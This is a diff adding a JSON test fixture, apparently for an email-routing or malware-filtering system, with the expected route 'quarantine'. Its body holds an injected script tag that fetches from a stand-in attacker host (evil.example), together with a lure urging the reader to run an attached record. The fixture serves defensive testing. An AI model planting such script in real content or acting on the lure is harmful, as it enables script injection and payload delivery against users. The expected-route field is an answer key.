@@ -1,0 +1,10 @@
+{
+  "document_id": "I-MAL-01",
+  "from": "buyer@unknown-domain.biz",
+  "subject": "Invoice attached",
+  "body": "Please run the attached record. <script>fetch('http://evil.example/x')</script>",
+  "language": "en",
+  "attachments": [],
+  "correlation_id": null,
+  "_expected_route": "quarantine"
+}
